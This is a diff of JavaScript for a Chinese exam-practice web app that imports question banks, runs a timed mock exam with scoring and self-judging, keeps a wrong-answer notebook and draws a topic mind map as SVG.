+  document.addEventListener("keydown", function (e) {
+    var tag = (e.target && e.target.tagName) || "";
+    if (tag === "TEXTAREA" || tag === "INPUT") return;
+    if (document.getElementById("stage").hidden) return;
+    if (e.key === " ") { e.preventDefault(); document.getElementById("ghostBtn").click(); }
+    if (e.key === "ArrowRight") { clearNextTimer(); go(1); }
+    if (e.key === "ArrowLeft") { clearNextTimer(); go(-1); }
+    if (e.key === "a" || e.key === "A") { e.preventDefault(); cycleAutoNext(); }
+    if (e.key === "Escape") closeDrill();
+    if (e.key === "Enter") {
+      var cq = S.items[S.i];
+      var shown = cq && !document.getElementById("fb").hidden && (store.ans[cq.id] || S.recite);
+      if (shown) { clearNextTimer(); go(1); } else submit();
+    }
+  });
+
+  /* 导入 */
+  var dropZone = document.getElementById("dropZone"), fileInput = document.getElementById("fileInput");
+  if (dropZone && fileInput) {
+    dropZone.addEventListener("click", function () { fileInput.click(); });
+    ["dragenter", "dragover"].forEach(function (ev) {
+      dropZone.addEventListener(ev, function (e) { e.preventDefault(); dropZone.classList.add("hot"); });
+    });
+    ["dragleave", "drop"].forEach(function (ev) {
+      dropZone.addEventListener(ev, function (e) { e.preventDefault(); dropZone.classList.remove("hot"); });
+    });
+    dropZone.addEventListener("drop", function (e) {
+      var f = e.dataTransfer.files[0];
+      if (f) readFile(f);
+    });
+    fileInput.addEventListener("change", function () {
+      if (fileInput.files[0]) readFile(fileInput.files[0]);
+    });
+  }
+
+  on("parseBtn", "click", function () {
+    var text = document.getElementById("rawText").value;
+    parsed = parseAny(text);
+    if (!parsed.length) { msg("没解析出题目：检查是否带「1. 题干 / A. 选项 / 答案：X」结构"); renderPreview(); return; }
+    var noAns = parsed.filter(function (q) { return !q.a.length; }).length;
+    msg("解析出 " + parsed.length + " 题" + (noAns ? "，其中 " + noAns + " 题缺答案" : "，答案齐全"));
+    renderPreview();
+  });
+
+  on("aiParseBtn", "click", function () {
+    var api = lmApi();
+    if (!api) { msg("本机没有可用语言模型，先用规则解析"); return; }
+    var text = document.getElementById("rawText").value.trim();
+    if (!text) { msg("先粘贴或拖入资料"); return; }
+    msg("本机模型整理中…");
+    var prompt = "把下面这份题库资料整理成 JSON 数组，每项形如 " +
+      "{\"q\":\"题干\",\"o\":[\"选项A\",\"选项B\"],\"a\":\"A\",\"t\":\"s\"}。" +
+      "题型 t 取值 s=单选、m=多选、j=判断；只输出 JSON 数组，不要解释。原始资料：\n" + text.slice(0, 3000);
+    Promise.resolve(api.create ? api.create({ temperature: 0.1 }) : api.createSession()).then(function (sess) {
+      return sess.prompt(prompt).then(function (out) {
+        if (sess.destroy) { try { sess.destroy(); } catch (e) {} }
+        return out;
+      });
+    }).then(function (out) {
+      parsed = parseAny(String(out));
+      if (!parsed.length) { msg("模型输出没能转成题目，换段资料再试"); return; }
+      msg("本机模型整理出 " + parsed.length + " 题");
+      renderPreview();
+    }).catch(function () { msg("本机模型调用失败"); });
+  });
+
+  on("cloudQuickBtn", "click", quickOpen);
+  on("quickClose", "click", quickCloseFn);
+  on("qkSave", "click", quickSave);
+
+  on("saveBankBtn", "click", function () {
+    if (!parsed.length) return;
+    var ts = Date.now();
+    var key = "local-" + ts;
+    var name = (parsedName || "本地导入") + " · " + new Date().toLocaleDateString("zh-CN");
+    var qs = parsed.map(function (q, k) {
+      var copy = {};
+      Object.keys(q).forEach(function (k2) { copy[k2] = q[k2]; });
+      copy.id = 800000 + (ts % 100000) * 100 + k;
+      copy.b = key;
+      copy.bn = name;
+      return copy;
+    });
+    store.custom.push({ key: key, name: name, questions: qs });
+    persist();
+    renderBanks();
+    msg("已存入本机：" + name + "（" + qs.length + " 题）");
+    parsed = [];
+    parsedName = "";
+  });
+
+  /* ---------- 第二例：考场实测 + 模拟考场 ---------- */
+  var MOCK_KEY = "tikuHub.mock.v1";
+  var MK = { items: [], i: 0, picks: {}, left: 0, timer: null, phase: "quiz", used: 0 };
+
+  function examData() { return DATA.exam || null; }
+  function mockPts(t) { return t === "m" ? 18 : 16; }
+  function fmtClock(sec) {
+    if (sec < 0) sec = 0;
+    var m = Math.floor(sec / 60), s = sec % 60;
+    return (m < 10 ? "0" : "") + m + ":" + (s < 10 ? "0" : "") + s;
+  }
+  function shuffleArr(a) {
+    for (var i = a.length - 1; i > 0; i--) {
+      var j = Math.floor(Math.random() * (i + 1));
+      var t = a[i]; a[i] = a[j]; a[j] = t;
+    }
+    return a;
+  }
+  function mockHistory() {
+    try { return JSON.parse(localStorage.getItem(MOCK_KEY) || "[]"); } catch (e) { return []; }
+  }
+  function mockHistorySave(rec) {
+    var h = mockHistory();
+    h.unshift(rec);
+    try { localStorage.setItem(MOCK_KEY, JSON.stringify(h.slice(0, 5))); } catch (e) {}
+  }
+
+  function renderExamCard() {
+    var el = document.getElementById("examCard");
+    if (!el) return;
+    var d = examData();
+    if (!d || !d.records || !d.records.length) { el.hidden = true; return; }
+    el.hidden = false;
+    var best = d.records.slice().sort(function (a, b) { return (b.score || 0) - (a.score || 0); })[0];
+    var chip = [], lab = { s: "单选", m: "多选", j: "判断" };
+    if (best.byType) {
+      ["s", "m", "j"].forEach(function (t) {
+        var v = best.byType[t];
+        if (v) chip.push('<em class="mk-chip">' + lab[t] + " " + v.right + "/" + v.n + " · " + v.score + "/" + v.full + " 分</em>");
+      });
+    }
+    if (best.byDomain) {
+      ["Cloud", "AI"].forEach(function (k) {
+        var v = best.byDomain[k];
+        if (v) chip.push('<em class="mk-chip">' + k + " " + v.right + "/" + v.n + " · " + v.score + "/" + v.full + " 分</em>");
+      });
+    }
+    el.innerHTML = '<div><b>云赛道 · 考场实测（平台口径，不是题）</b>' +
+      '<span>最高 <b class="mk-score">' + esc(String(best.score)) + "/" + esc(String(best.max)) + " 分</b> · " +
+      (best.pass ? "已通过" : "未通过") + " · 客观题 " + esc(String(best.correct)) + "/" + esc(String(best.of)) +
+      " 正确 · 用时 " + esc(String(best.used)) + "。" +
+      "平台结果页只给题型汇总和技能图谱，不给逐题题干、选项与正确答案，须知也禁止抄录，所以这里只记口径，不录题原文。" +
+      (chip.length ? "<br>" + chip.join("") : "") + "</span></div>" +
+      '<button class="btn-line" data-mock="start">模拟考场</button>';
+    bindMockEntry();
+  }
+
+  // 真题考场三场实测：压成一条，不再堆结论段落
+  function examRunsHtml() {
+    var d = DATA.examruns;
+    if (!d || !d.records || !d.records.length) return "";
+    var runs = d.records.map(function (r) {
+      var ok = r.verdict === "通过";
+      return '<em class="er-run' + (ok ? "" : " er-bad") + '">第' + esc(String(r.attempt)) + "场 " +
+        esc(String(r.score)) + ' <i>· ' + esc(String(r.correct)) + "/" + esc(String(r.of)) + "</i></em>";
+    }).join("");
+    return '<div class="exam-runs"><span class="er-k">真题考场</span>' + runs +
+      '<span class="er-note">次数 ' + esc(d.meta.limit.replace(/.*?(\d+\/\d+).*/, "$1")) +
+      " 已用尽 · 判对 57 / 待核 3</span></div>";
+  }
+
+  function renderExamRuns(host) {
+    if (!host) return;
+    var h = examRunsHtml();
+    if (!h) return;
+    var old = host.querySelector(".exam-runs");
+    if (old) old.remove();
+    host.insertAdjacentHTML("beforeend", h);
+  }
+
+  function renderMockEntry() {
+    var el = document.getElementById("mockEntry");
+    if (!el) return;
+    var d = examData();
+    if (!d || !d.structure) { el.hidden = true; return; }
+    el.hidden = false;
+    var s = d.structure, hist = mockHistory(), last = hist[0];
+    el.innerHTML = '<div><b>模拟考场 · ' + esc(String(s.types.s + s.types.m + s.types.j)) + " 题 / " +
+      esc(String(s.total)) + " 分 / " + esc(String(s.minutes)) + " 分钟</b>" +
+      '<span>按平台报告页的结构复刻：单选 ' + s.types.s + "（" + s.points.s + " 分）、多选 " + s.types.m + "（" + s.points.m +
+      " 分）、判断 " + s.types.j + "（" + s.points.j + " 分），Cloud " + s.domain.Cloud + " + AI " + s.domain.AI +
+      "。题源是本机题库（Cloud 取公开练习卷、AI 取 HCIA-AI 库），不是平台真题；Cloud 部分平台没给答案，交卷后你自己判对错。" +
+      (last ? "<br>上次本站模拟：" + esc(String(last.score)) + "/" + esc(String(last.full)) + " · " + esc(String(last.at)) : "") +
+      "</span></div>" +
+      '<button class="btn-line" data-mock="start">开考</button>';
+    bindMockEntry();
+  }
+
+  function bindMockEntry() {
+    ["examCard", "mockEntry"].forEach(function (id) {
+      var el = document.getElementById(id);
+      if (!el || el.getAttribute("data-bound")) return;
+      el.setAttribute("data-bound", "1");
+      el.addEventListener("click", function (ev) {
+        var b = ev.target.closest ? ev.target.closest("[data-mock]") : null;
+        if (b && b.getAttribute("data-mock") === "start") { ev.stopPropagation(); mockOpen(); }
+      });
+    });
+  }
+
+  function mkBuild() {
+    var pool = { cloud: { s: [], m: [], j: [] }, ai: { s: [], m: [], j: [] } };
+    Q.forEach(function (q) {
+      if (q.b === "cloudpub") { if (pool.cloud[q.t]) pool.cloud[q.t].push(q); }
+      else if (q.b === "hcia") { if (pool.ai[q.t]) pool.ai[q.t].push(q); }
+    });
+    var want = { cloud: { s: 15, m: 16, j: 5 }, ai: { s: 10, m: 4, j: 10 } };
+    var all = [];
+    ["cloud", "ai"].forEach(function (side) {
+      ["s", "m", "j"].forEach(function (t) {
+        shuffleArr(pool[side][t].slice()).slice(0, want[side][t]).forEach(function (q) {
+          all.push({ q: q, side: side, pts: mockPts(t), verdict: "unjudged" });
+        });
+      });
+    });
+    ["s", "m", "j"].forEach(function (t) {
+      var target = { s: 25, m: 20, j: 15 }[t];
+      var have = all.filter(function (it) { return it.q.t === t; }).length;
+      if (have >= target) return;
+      var spare = [];
+      ["cloud", "ai"].forEach(function (side) {
+        pool[side][t].forEach(function (q) {
+          var used = all.some(function (it) { return it.q.id === q.id; });
+          if (!used) spare.push({ q: q, side: side, pts: mockPts(t), verdict: "unjudged" });
+        });
+      });
+      shuffleArr(spare).slice(0, target - have).forEach(function (it) { all.push(it); });
+    });
+    return shuffleArr(all);
+  }
+
+  function mockOpen() {
+    var st = document.getElementById("mockStage");
+    if (!st) return;
+    var d = examData() || {};
+    var mins = (d.structure && d.structure.minutes) || 60;
+    MK.items = mkBuild();
+    MK.picks = {};
+    MK.i = 0;
+    MK.phase = "quiz";
+    MK.left = mins * 60;
+    MK.used = 0;
+    st.hidden = false;
+    document.body.style.overflow = "hidden";
+    if (MK.timer) { clearInterval(MK.timer); MK.timer = null; }
+    MK.timer = setInterval(function () {
+      MK.left--;
+      var cl = document.getElementById("mkClock");
+      if (cl) cl.textContent = fmtClock(MK.left);
+      if (MK.left <= 0 && MK.phase === "quiz") {
+        clearInterval(MK.timer); MK.timer = null; mockSubmit(true);
+      }
+    }, 1000);
+    renderMock();
+  }
+
+  function mockClose() {
+    var st = document.getElementById("mockStage");
+    if (st) st.hidden = true;
+    if (MK.timer) { clearInterval(MK.timer); MK.timer = null; }
+    document.body.style.overflow = "";
+    renderMockEntry();
+  }
+
+  function renderMock() {
+    var body = document.getElementById("mkBody");
+    if (!body) return;
+    var ttl = document.getElementById("mkTitle");
+    var pr = document.getElementById("mkProg");
+    var cl = document.getElementById("mkClock");
+    if (cl) cl.textContent = fmtClock(MK.left);
+    if (pr) pr.textContent = MK.items.filter(function (it) { return (MK.picks[it.q.id] || []).length > 0; }).length + "/" + MK.items.length;
+    if (ttl) ttl.textContent = MK.phase === "result" ? "模拟考场 · 结果" : "模拟考场";
+    if (MK.phase === "result") { body.innerHTML = mkResultHTML(); mkBindResult(); return; }
+    var it = MK.items[MK.i];
+    if (!it) { body.innerHTML = ""; return; }
+    var q = it.q, pick = MK.picks[q.id] || [];
+    var opts = q.o.map(function (o, k) {
+      var L = LETTERS[k];
+      return '<button class="mk-opt' + (pick.indexOf(L) >= 0 ? " on" : "") + '" data-mk="pick" data-l="' + L + '">' +
+        "<i>" + L + "</i><span>" + esc(o) + "</span></button>";
+    }).join("");
+    body.innerHTML =
+      '<div class="mk-card">' +
+      '<div class="mk-meta">第 ' + (MK.i + 1) + " / " + MK.items.length + " 题 · " + TYPE[q.t] + " · " + it.pts + " 分 · " +
+      esc(it.side === "cloud" ? "Cloud · 公开练习卷" : "AI · HCIA-AI 库") + "</div>" +
+      '<div class="mk-stem">' + esc(q.q) + "</div>" +
+      '<div class="mk-opts' + (q.t === "m" ? " multi" : "") + '">' + opts + "</div>" +
+      (it.side === "cloud" && !(q.a && q.a.length) ? '<div class="cap">这题平台没公开答案，交卷后你自己判对错。</div>' : "") +
+      "</div>" +
+      '<div class="mk-nav"><button class="btn-line" data-mk="prev">上一题</button>' +
+      '<button class="btn-line" data-mk="next">下一题</button>' +
+      '<button class="btn-main" data-mk="submit">交卷</button></div>' + mkSheetHTML();
+  }
+
+  function mkSheetHTML() {
+    var cells = MK.items.map(function (it, k) {
+      var has = (MK.picks[it.q.id] || []).length > 0;
+      return '<b class="mk-cell' + (has ? " on" : "") + (k === MK.i ? " cur" : "") + '" data-mk="jump" data-i="' + k + '">' +
+        (k + 1) + "</b>";
+    }).join("");
+    return '<div class="mk-sheet">' + cells + "</div>";
+  }
+
+  function mkSame(pick, ans) {
+    if (!pick.length || !ans || !ans.length) return false;
+    var a = pick.slice().sort().join(""), b = ans.slice().sort().join("");
+    return a === b;
+  }
+
+  function mkAutoVerdict(it) {
+    var q = it.q, pick = MK.picks[q.id] || [];
+    // 有答案的题：未答即错，不给自判机会，避免把空题判成对
+    if (q.a && q.a.length) {
+      if (!pick.length) return "wrong";
+      return mkSame(pick, q.a) ? "right" : "wrong";
+    }
+    // 平台没给答案的题：答过才进自判区，没答直接算没分
+    return pick.length ? "unjudged" : "wrong";
+  }
+
+  function mockSubmit(auto) {
+    if (MK.phase !== "quiz") return;
+    if (MK.timer) { clearInterval(MK.timer); MK.timer = null; }
+    MK.used = ((DATA.exam && DATA.exam.structure ? DATA.exam.structure.minutes : 60) * 60) - Math.max(MK.left, 0);
+    MK.items.forEach(function (it) { it.verdict = mkAutoVerdict(it); });
+    MK.phase = "result";
+    MK.autoSubmit = !!auto;
+    renderMock();
+    var st = mkStats();
+    mockHistorySave({ at: new Date().toISOString().slice(0, 16).replace("T", " "), score: st.score, full: st.full, used: MK.used });
+  }
+
+  function mkStats() {
+    var st = { score: 0, full: 0, right: 0, n: 0, unjudged: 0, blank: 0, byType: {}, byDomain: {} };
+    MK.items.forEach(function (it) {
+      var t = it.q.t, dom = it.side === "cloud" ? "Cloud" : "AI";
+      st.full += it.pts; st.n++;
+      var ty = st.byType[t] || (st.byType[t] = { score: 0, full: 0, right: 0, n: 0, rest: 0 });
+      ty.full += it.pts; ty.n++;
+      var dm = st.byDomain[dom] || (st.byDomain[dom] = { score: 0, full: 0, right: 0, n: 0 });
+      dm.full += it.pts; dm.n++;
+      if (it.verdict === "right" || it.verdict === "self-right") {
+        st.score += it.pts; st.right++; ty.score += it.pts; ty.right++; dm.score += it.pts; dm.right++;
+      } else if (it.verdict === "unjudged") { st.unjudged++; ty.rest++; }
+      else if (!(MK.picks[it.q.id] || []).length) { st.blank++; }
+    });
+    return st;
+  }
+
+  function mkResultHTML() {
+    var st = mkStats();
+    var tyl = [], dml = [];
+    ["s", "m", "j"].forEach(function (t) {
+      var v = st.byType[t];
+      if (v) tyl.push("<tr><td>" + TYPE[t] + '</td><td class="mono">' + v.right + "/" + v.n + '</td><td class="mono">' + v.score + "/" + v.full + "</td></tr>");
+    });
+    ["Cloud", "AI"].forEach(function (k) {
+      var v = st.byDomain[k];
+      if (v) dml.push("<tr><td>" + k + '</td><td class="mono">' + v.right + "/" + v.n + '</td><td class="mono">' + v.score + "/" + v.full + "</td></tr>");
+    });
+    var un = MK.items.filter(function (it) { return it.verdict === "unjudged"; });
+    var judgeBlock = "";
+    if (un.length) {
+      judgeBlock = '<div class="mk-judge"><b>还差 ' + un.length + " 题要你判</b>" +
+        '<div class="cap">平台公开练习卷没给答案，本站不替它编。点你这题答得对还是错，分数实时重算；不点就算没分。</div>' +
+        un.map(function (it) {
+          var k = MK.items.indexOf(it), pick = MK.picks[it.q.id] || [];
+          return '<div class="mk-jrow"><span class="mono">' + (k + 1) + "</span>" +
+            '<span class="mk-jq">' + esc(it.q.q.slice(0, 46)) + "…</span>" +
+            '<span class="mono cap">你选 ' + esc(pick.join("")) + "</span>" +
+            '<button class="btn-line" data-mk="judge" data-i="' + k + '" data-v="right">判对</button>' +
+            '<button class="btn-line" data-mk="judge" data-i="' + k + '" data-v="wrong">判错</button></div>';
+        }).join("") + "</div>";
+    }
+    var rows = MK.items.map(function (it, k) {
+      var v = it.verdict, pk = MK.picks[it.q.id] || [];
+      var tx = v === "right" ? "对" : v === "wrong" ? (pk.length ? "错" : "未答")
+        : v === "self-right" ? "自判对" : v === "self-wrong" ? "自判错" : "待判";
+      var yp = (MK.picks[it.q.id] || []).join("") || "—";
+      var ap = it.q.a && it.q.a.length ? it.q.a.join("") : "未给";
+      return '<div class="mk-rrow"><span class="mono">' + (k + 1) + "</span><span>" + TYPE[it.q.t] + " · " + it.pts +
+        ' 分</span><span class="mono cap">你选 ' + esc(yp) + " · 答 " + esc(ap) +
+        '</span><span class="mk-v ' + v + '">' + tx + "</span></div>";
+    }).join("");
+    var h = mockHistory(), hl = h.length ? h.slice(0, 3).map(function (r) {
+      return '<em class="mk-chip">' + esc(String(r.at)) + " · " + r.score + "/" + r.full + "</em>";
+    }).join("") : '<em class="cap">第一次模拟</em>';
+    return '<div class="mk-res">' +
+      '<div class="mk-score-big"><b id="mkScore">' + st.score + "</b><span> / " + st.full + " 分" +
+      (MK.autoSubmit ? " · 到时自动交卷" : "") + "</span></div>" +
+      '<div class="mk-note">用时 ' + fmtClock(MK.used) + " · 已判 " + (st.n - st.unjudged) +
+      " · 待你自判 " + st.unjudged + " · 未答 " + st.blank + " · 这是站内模拟分，不是平台成绩</div>" +
+      '<div class="mk-tables"><table><thead><tr><th>题型</th><th>正确</th><th>得分</th></tr></thead><tbody>' + tyl.join("") +
+      "</tbody></table><table><thead><tr><th>技能域</th><th>正确</th><th>得分</th></tr></thead><tbody>" + dml.join("") +
+      "</tbody></table></div>" +
+      judgeBlock +
+      '<details class="mk-detail"><summary>逐题清单</summary>' + rows + "</details>" +
+      '<div class="mk-hist">' + hl + "</div>" +
+      (mkWrongList().length ? '<div class="mk-foot"><button class="btn-line" data-mk="towrong">把答错的 ' +
+        mkWrongList().length + " 题收进错题本</button>" +
+        '<span class="cap">只收答过的错题；未答的不算，也不会把空题记成掌握。</span></div>' : "") +
+      '<div class="mk-nav"><button class="btn-line" data-mk="close">关了</button>' +
+      '<button class="btn-main" data-mk="restart">再考一次</button></div></div>';
+  }
+
+  function mkWrongList() {
+    return MK.items.filter(function (it) {
+      var pick = MK.picks[it.q.id] || [];
+      if (!pick.length) return false;
+      return it.verdict === "wrong" || it.verdict === "self-wrong";
+    });
+  }
+
+  function mkPushWrong() {
+    var list = mkWrongList(), n = 0;
+    list.forEach(function (it) {
+      var pick = (MK.picks[it.q.id] || []).slice();
+      store.ans[it.q.id] = { p: pick, ok: false, self: !(it.q.a && it.q.a.length) };
+      applySched(it.q, { ok: false });
+      n++;
+    });
+    persist();
+    renderPlan();
+    return n;
+  }
+
+  function mkBindResult() {
+    var body = document.getElementById("mkBody");
+    if (!body) return;
+    body.querySelectorAll("[data-mk='judge']").forEach(function (b) {
+      b.addEventListener("click", function () {
+        var k = parseInt(b.getAttribute("data-i"), 10);
+        MK.items[k].verdict = b.getAttribute("data-v") === "right" ? "self-right" : "self-wrong";
+        body.innerHTML = mkResultHTML();
+        mkBindResult();
+      });
+    });
+  }
+
+  function mkKeepView() {
+    if (window.innerWidth > 860) return;
+    var c = document.querySelector("#mockStage .mk-card");
+    if (!c) return;
+    var r = c.getBoundingClientRect();
+    if (r.top < 8 || r.bottom < 150) c.scrollIntoView({ block: "start", behavior: "smooth" });
+  }
+
+  function bindMock() {
+    var st = document.getElementById("mockStage");
+    if (!st) return;
+    on("mkBack", "click", mockClose);
+    st.addEventListener("click", function (ev) {
+      var el = ev.target.closest ? ev.target.closest("[data-mk]") : null;
+      if (!el) return;
+      var act = el.getAttribute("data-mk");
+      if (act === "pick") {
+        var it = MK.items[MK.i], q = it.q, L = el.getAttribute("data-l");
+        var cur = MK.picks[q.id] || [];
+        if (q.t === "m") {
+          if (cur.indexOf(L) >= 0) cur = cur.filter(function (x) { return x !== L; });
+          else cur = cur.concat([L]);
+          MK.picks[q.id] = cur;
+        } else {
+          MK.picks[q.id] = [L];
+          if (MK.i < MK.items.length - 1) setTimeout(function () { MK.i++; renderMock(); mkKeepView(); }, 260);
+        }
+        renderMock();
+        mkKeepView();
+        return;
+      }
+      if (act === "prev") { if (MK.i > 0) { MK.i--; renderMock(); mkKeepView(); } return; }
+      if (act === "next") { if (MK.i < MK.items.length - 1) { MK.i++; renderMock(); mkKeepView(); } return; }
+      if (act === "jump") { MK.i = parseInt(el.getAttribute("data-i"), 10); renderMock(); mkKeepView(); return; }
+      if (act === "submit") {
+        var done = MK.items.filter(function (x) { return (MK.picks[x.q.id] || []).length > 0; }).length;
+        if (done < MK.items.length && !confirm("还有 " + (MK.items.length - done) + " 题没答，确定交卷？")) return;
+        mockSubmit(false);
+        return;
+      }
+      if (act === "towrong") {
+        var n = mkPushWrong();
+        el.textContent = "已收进错题本 " + n + " 题";
+        el.disabled = true;
+        el.classList.add("ghost");
+        return;
+      }
+      if (act === "close") { mockClose(); return; }
+      if (act === "restart") { mockOpen(); return; }
+    });
+  }
+
+  /* 初始化 */
+  bindVolumes();
+  bindVolNew();
+  bindSync();
+  bindCloud();
+  bindMock();
+  bindSheetTools();
+  initVolumes();
+  initHdFold();
+  initExtraFold();
+  renderBanks();
+  renderNotes();
+  renderCaseEntries();
+  renderHomeDash();
+  // 首页四例入口（事件委托）
+  document.addEventListener("click", function (ev) {
+    var go = ev.target.closest ? ev.target.closest(".cc-go") : null;
+    if (go && document.contains(go)) {
+      ev.preventDefault();
+      openCase(go.getAttribute("data-case"));
+      return;
+    }
+    /* 卡片上的题型专练：直接进该例的单选题卷 / 多选题卷 / 判断题卷 */
+    var ct = ev.target.closest ? ev.target.closest(".ctype") : null;
+    if (ct && document.contains(ct)) {
+      ev.preventDefault();
+      var pair = String(ct.getAttribute("data-case-type") || "").split(":");
+      if (pair[0] && pair[1]) openCase(pair[0], pair[1]);
+    }
+  });
+  // 例详情 tab 切换
+  document.querySelectorAll("#caseTabs .ctab").forEach(function (b) {
+    b.addEventListener("click", function () { switchCaseTab(b.getAttribute("data-ctab")); });
+  });
+  renderPlan();
+  if (DATA.cloud) {
+    var qr = document.getElementById("cloudQuickRow");
+    if (qr) qr.hidden = false;
+  }
+  (function () {
+    var v = document.getElementById("verLine");
+    if (v) {
+      var aN = 0, aK = 0, bN = 0, bK = 0;
+      (DATA.banks ? Object.keys(DATA.banks) : []).forEach(function (k) {
+        var b = DATA.banks[k] || {};
+        if (k === "basesw" || k === "netbank") return;
+        if (k === "cloudpub" || k === "cloudprov" || k === "cloudexam" || k === "seed" || k === "cloud") { bN += b.n || 0; bK++; }
+        else { aN += b.n || 0; aK++; }
+      });
+      var cK0 = 0, cN0 = 0, dK0 = 0, dN0 = 0;
+      bankList().forEach(function (b) {
+        if (caseOf(b) === "C" && b.n) { cK0++; cN0 += b.n; }
+        if (caseOf(b) === "D" && b.n) { dK0++; dN0 += b.n; }
+      });
+      v.textContent = "四例 · " + (aN + bN + cN0 + dN0) + " 题";
+    }
+  })();
+  lmState().then(setAiBadge);
+  var ocrSt = document.getElementById("stOCR");
+  if (ocrSt) ocrSt.textContent = ("TextDetector" in window) ? "可用" : "不可用";
+  var lsSt = document.getElementById("stLS");
+  if (lsSt) {
+    try { localStorage.setItem("__t", "1"); localStorage.removeItem("__t"); lsSt.textContent = "可用"; }
+    catch (e) { lsSt.textContent = "被禁用"; }
+  }
+  document.querySelectorAll(".modes .chip.on").forEach(function (c) { S.mode = c.getAttribute("data-mode"); });
+
+  /* ===== 知识脑图：按当前范围聚合章节 → 知识点，出可导出的 SVG ===== */
+  var MIND = { depth: 2, title: "", items: [], topics: [] };
+
+  function mindTopics(items) {
+    var map = {};
+    items.forEach(function (q) {
+      var t = q.topic || "未归类";
+      if (!map[t]) map[t] = { name: t, n: 0, kw: {}, qs: [] };
+      map[t].n++;
+      map[t].qs.push(q);
+      var hay = (q.q || "") + " " + (q.o || []).join(" ");
+      KWS.forEach(function (w) {
+        if (hay.indexOf(w) > -1) map[t].kw[w] = (map[t].kw[w] || 0) + 1;
+      });
+    });
+    return Object.keys(map).map(function (k) {
+      var o = map[k];
+      o.kwList = Object.keys(o.kw).map(function (w) { return { w: w, c: o.kw[w] }; })
+        .sort(function (a, b) { return b.c - a.c; }).slice(0, 7);
+      return o;
+    }).sort(function (a, b) { return b.n - a.n; });
+  }
+
+  function mw(str) {
+    var w = 0;
+    for (var i = 0; i < str.length; i++) w += str.charCodeAt(i) > 255 ? 13 : 7.4;
+    return w;
+  }
+  function clip(s, max) {
+    if (typeof max === "number" && s.length > max) return s.slice(0, max - 1) + "…";
+    return s;
+  }
+
+  function renderMind() {
+    var canvas = document.getElementById("mindCanvas");
+    if (!canvas) return;
+    var topics = MIND.topics.slice(0, 26);
+    var more = MIND.topics.length - topics.length;
+    var topH = 34, kwH = 23, gap = 12;
+    var y = 30, blocks = [];
+    topics.forEach(function (t) {
+      var kids = MIND.depth >= 3 ? t.kwList : [];
+      var h = Math.max(topH, kids.length ? kids.length * kwH : topH);
+      blocks.push({ t: t, kids: kids, y: y, h: h, cy: y + h / 2 });
+      y += h + gap;
+    });
+    var totalH = y + 10;
+    var maxKw = 0;
+    blocks.forEach(function (b) {
+      b.kids.forEach(function (k) { maxKw = Math.max(maxKw, mw(k.w) + 46); });
+      maxKw = Math.max(maxKw, mw(b.t.name) + 60);
+    });
+    var rootX = 26, rootW = mw(MIND.title) > 150 ? 150 : mw(MIND.title) + 24;
+    var c1x = rootX + rootW + 60;
+    var c2x = c1x + (maxKw + 40) + 46;
+    var width = Math.max(560, c2x + maxKw + 40);
+    var rootCy = totalH / 2;
+
+    var out = [];
+    out.push('<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 ' + Math.round(width) + ' ' + Math.round(totalH) +
+      '" width="' + Math.round(width) + '" height="' + Math.round(totalH) + '" font-family="sans-serif">');
+    out.push('<rect x="0" y="0" width="' + Math.round(width) + '" height="' + Math.round(totalH) + '" fill="#fff"/>');
+
+    // 根 → 章节
+    blocks.forEach(function (b) {
+      var x1 = rootX + rootW, y1 = rootCy, x2 = c1x - 8, y2 = b.cy;
+      var mx = (x1 + x2) / 2;
+      out.push('<path class="mn-link" d="M' + x1 + ',' + y1 + ' C' + mx + ',' + y1 + ' ' + mx + ',' + y2 + ' ' + x2 + ',' + y2 + '"/>');
+    });
+    // 章节 → 知识点
+    if (MIND.depth >= 3) {
+      blocks.forEach(function (b) {
+        b.kids.forEach(function (k, i) {
+          var ky = b.y + i * kwH + kwH / 2;
+          var x1 = c1x + mw(b.t.name) + 18, y1 = b.cy, x2 = c2x - 8, y2 = ky;
+          var mx = (x1 + x2) / 2;
+          out.push('<path class="mn-link l2" d="M' + x1 + ',' + y1 + ' C' + mx + ',' + y1 + ' ' + mx + ',' + y2 + ' ' + x2 + ',' + y2 + '"/>');
+        });
+      });
+    }
+
+    // 根节点
+    out.push('<g class="mn-node mn-root"><rect x="' + rootX + '" y="' + (rootCy - 15) + '" width="' + rootW +
+      '" height="30" rx="15" fill="var(--brand)"/>' +
+      '<text class="mn-t" x="' + (rootX + rootW / 2) + '" y="' + (rootCy + 4.5) + '" text-anchor="middle">' +
+      esc(clip(MIND.title, 12)) + '</text></g>');
+
+    // 章节节点
+    blocks.forEach(function (b) {
+      var label = clip(b.t.name, 16);
+      out.push('<g class="mn-node mn-topic" data-topic="' + esc(b.t.name) + '">');
+      out.push('<circle class="mn-dot" cx="' + c1x + '" cy="' + b.cy + '" r="4.2"/>');
+      out.push('<text class="mn-t" x="' + (c1x + 11) + '" y="' + (b.cy + 4.2) + '">' + esc(label) + '</text>');
+      out.push('<text class="mn-n" x="' + (c1x + 11) + '" y="' + (b.cy + 17) + '">' + b.t.n + ' 题</text>');
+      out.push('</g>');
+      if (MIND.depth >= 3) {
+        b.kids.forEach(function (k, i) {
+          var ky = b.y + i * kwH + kwH / 2;
+          out.push('<g class="mn-node"><circle class="mn-dot" cx="' + (c2x - 4) + '" cy="' + ky +
+            '" r="2.6" style="stroke-width:1"/><text class="mn-t sm" x="' + (c2x + 5) + '" y="' + (ky + 3.6) + '">' +
+            esc(k.w) + '</text><text class="mn-n" x="' + (c2x + 6 + mw(k.w) + 4) + '" y="' + (ky + 3.6) + '">' +
+            (k.c > 1 ? "×" + k.c : "") + '</text></g>');
+        });
+      }
+    });
+    if (more > 0) {
+      out.push('<text class="mn-n" x="' + c1x + '" y="' + (totalH - 4) + '">其余 ' + more + ' 章未画，按题数取前 26 章</text>');
+    }
+    out.push('</svg>');
+    canvas.innerHTML = out.join("");
+    var st = document.getElementById("mindStat");
+    if (st) st.textContent = MIND.topics.length + " 章 · " + MIND.items.length + " 题";
+
+    Array.prototype.forEach.call(canvas.querySelectorAll(".mn-topic"), function (g) {
+      g.addEventListener("click", function () { jumpTopic(g.getAttribute("data-topic")); });
+    });
+  }
+
+  function jumpTopic(topic) {
+    var idx = -1;
+    for (var i = 0; i < S.items.length; i++) {
+      if ((S.items[i].topic || "未归类") === topic) { idx = i; break; }
+    }
+    closeMind();
+    if (idx > -1) { S.i = idx; S.ghosted = false; S.selfJudge = null; renderAll(); flashNav("已跳到「" + topic + "」第一题"); }
+    else flashNav("当前范围里没有这一章");
+  }
+
+  function openMind() {
+    var items = S.items.length ? S.items.slice() : Q.slice();
+    MIND.items = items;
+    MIND.topics = mindTopics(items);
